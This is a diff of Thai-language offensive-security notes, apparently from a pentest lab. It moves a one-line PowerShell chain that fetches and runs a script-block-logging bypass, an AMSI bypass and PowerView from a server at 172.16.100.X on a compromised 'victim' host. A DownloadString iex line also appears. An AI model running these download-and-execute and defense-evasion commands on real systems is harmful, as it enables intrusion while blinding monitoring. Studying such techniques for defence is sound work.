@@ -4,6 +4,11 @@
 
 ใช้เมื่อ: ได้ shell บนเครื่องเหยื่อแล้ว และอยากรัน PowerView หรือ tool อื่นๆ
 
+```
+```powershell
+powershell -c "iex (iwr http://172.16.100.X/sbloggingbypass.txt -UseBasicParsing);iex (iwr http://172.16.100.X/Amsi-Byp.txt -UseBasicParsing);iex (iwr http://172.16.100.X/PowerView.ps1 -UseBasicParsing)"
+```
+
 ```powershell
 # ขั้นที่ 1: ปิดกล้องก่อน
 iex (New-Object System.NET.WebClient).DownloadString('http://172.16.100.X/sbloggingbypass.txt')
@@ -67,11 +72,8 @@ python -m http.server 80
 
 แทนที่จะรันทีละบรรทัด ให้ chain ทุกอย่างใน 1 คำสั่ง ประหยัดเวลาและลด noise:
 
-powershell
 
-```powershell
-powershell -c "iex (iwr http://172.16.100.X/sbloggingbypass.txt -UseBasicParsing);iex (iwr http://172.16.100.X/Amsi-Byp.txt -UseBasicParsing);iex (iwr http://172.16.100.X/PowerView.ps1 -UseBasicParsing)"
-```
+
 
 **3. ข้อจำกัดที่ต้องรู้ — PowerShell Transcripts**
 
